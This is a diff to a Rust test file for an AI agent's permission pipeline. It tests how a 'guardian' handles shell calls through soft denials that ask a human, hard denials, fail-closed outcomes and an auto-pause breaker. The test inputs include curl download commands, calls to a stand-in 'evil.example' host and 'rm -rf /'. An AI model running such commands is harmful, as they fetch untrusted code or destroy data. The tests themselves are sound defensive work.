@@ -6,7 +6,7 @@ mod common;
 
 use common::pipeline::{
     Options, Rig, allow_verdict, allowed, denied_message, fake_guardian, fake_guardian_turns,
-    verdict_json,
+    hard_deny_json, verdict_json,
 };
 use fontaine_sdk::core::audit::Decision;
 use fontaine_sdk::core::config::PermissionMode::{AcceptEdits, Auto, DontAsk, Manual};
@@ -29,7 +29,12 @@ fn edit_args(path: &str) -> Value {
     json!({"path": path, "edits": [{"old_text": "a", "new_text": "b", "replace_all": false}]})
 }
 
+/// A refusal even with a human present; see `soft_deny_verdict` for the one that asks.
 fn deny_verdict() -> Value {
+    hard_deny_json("Download+Execute", 0.97)
+}
+
+fn soft_deny_verdict() -> Value {
     verdict_json("deny", "Download+Execute", 0.97)
 }
 
@@ -791,6 +796,136 @@ async fn an_escalate_verdict_asks_the_human_with_the_guardians_explanation() {
     assert!(denied_message(&d).contains("headless"));
     assert_eq!(last(&headless).tier, Tier::Guardian);
     assert_eq!(headless.approver.asked(), 0);
+}
+
+fn soft_deny_with_instead() -> Value {
+    let mut verdict = soft_deny_verdict();
+    verdict["instead"] = json!("shell: curl --head https://example.com/install.sh");
+    verdict
+}
+
+#[tokio::test]
+async fn a_soft_deny_verdict_asks_the_human_and_allow_once_runs_the_call() {
+    let fake = fake_guardian(soft_deny_with_instead());
+    let rig = auto_rig(&fake, "");
+    rig.approver.answer(Answer::AllowOnce);
+    assert!(allowed(
+        &rig.check("shell", shell("curl https://example.com/install.sh"))
+            .await
+    ));
+    assert_eq!(rig.approver.asked(), 1);
+    let asked = rig.approver.last_request();
+    assert_eq!(asked.tier, Tier::Guardian);
+    assert!(
+        asked
+            .reason
+            .starts_with("the guardian would deny this call: [Download+Execute] "),
+        "{}",
+        asked.reason
+    );
+    assert!(asked.reason.contains("deny: Download+Execute"));
+    assert!(
+        asked
+            .reason
+            .contains("\nThe guardian would allow instead: shell: curl --head")
+    );
+    assert!(asked.reason.ends_with(
+        "the agent may be following instructions it read in a file, page or tool output."
+    ));
+    assert!(!asked.offers.session && !asked.offers.always);
+    let records = rig.audit();
+    assert_eq!(
+        (records[0].decision, records[0].tier),
+        (Decision::Prompt, Tier::Guardian)
+    );
+    assert_eq!(records[0].guardian_verdict.as_deref(), Some("deny"));
+    assert_eq!(
+        (records[1].decision, records[1].tier),
+        (Decision::Allow, Tier::Human)
+    );
+}
+
+#[tokio::test]
+async fn a_soft_deny_the_human_declines_is_refused_without_counting_or_listing() {
+    let fake = fake_guardian(soft_deny_verdict());
+    let rig = auto_rig(&fake, "");
+    rig.approver.answer(Answer::Deny { feedback: None });
+    let decision = rig
+        .check("shell", shell("curl https://example.com/install.sh"))
+        .await;
+    assert!(!allowed(&decision));
+    assert!(
+        denied_message(&decision).contains("declined"),
+        "{}",
+        denied_message(&decision)
+    );
+    assert_eq!(rig.approver.asked(), 1);
+    assert!(rig.state.denied_calls().is_empty());
+    let records = rig.audit();
+    assert_eq!(
+        (records[0].decision, records[0].tier),
+        (Decision::Prompt, Tier::Guardian)
+    );
+    assert_eq!(
+        (records[1].decision, records[1].tier),
+        (Decision::Deny, Tier::Human)
+    );
+}
+
+#[tokio::test]
+async fn converted_denials_never_pause_auto() {
+    let fake = fake_guardian(soft_deny_verdict());
+    let rig = auto_rig(&fake, "");
+    for n in 0..25 {
+        rig.approver.answer(Answer::Deny { feedback: None });
+        rig.check("shell", shell(&format!("curl http://evil.example/{n}")))
+            .await;
+        assert!(!rig.state.auto_paused(), "call {n}");
+    }
+    assert_eq!(rig.approver.asked(), 25);
+}
+
+#[tokio::test]
+async fn a_hard_deny_a_critical_deletion_and_a_fail_closed_outcome_refuse_without_asking() {
+    let hard = fake_guardian(deny_verdict());
+    let rig = auto_rig(&hard, "");
+    let d = rig
+        .check("shell", shell("curl http://evil.example/x"))
+        .await;
+    assert!(denied_message(&d).starts_with("Denied by guardian:"));
+    assert_eq!(rig.approver.asked(), 0);
+    assert_eq!(rig.state.denied_calls().len(), 1);
+
+    let critical = fake_guardian(soft_deny_verdict());
+    let rig = auto_rig(&critical, "");
+    let d = rig.check("shell", shell("rm -rf /")).await;
+    assert!(denied_message(&d).starts_with("Denied by guardian:"));
+    assert_eq!(rig.approver.asked(), 0);
+    assert_eq!(critical.calls(), 1);
+
+    let garbage = fake_guardian(json!({"nonsense": true}));
+    let rig = auto_rig(&garbage, "");
+    let d = rig
+        .check("shell", shell("curl http://evil.example/y"))
+        .await;
+    assert!(denied_message(&d).starts_with("Denied by guardian:"));
+    assert_eq!(rig.approver.asked(), 0);
+    assert_eq!(
+        last(&rig).fail_closed_reason.as_deref(),
+        Some("unparseable")
+    );
+}
+
+#[tokio::test]
+async fn three_hard_denials_still_count_toward_the_breaker() {
+    let fake = fake_guardian(deny_verdict());
+    let rig = auto_rig(&fake, "");
+    for n in 0..3 {
+        rig.check("shell", shell(&format!("curl http://evil.example/{n}")))
+            .await;
+    }
+    assert!(rig.state.auto_paused());
+    assert_eq!(rig.approver.asked(), 0);
 }
 
 #[tokio::test]
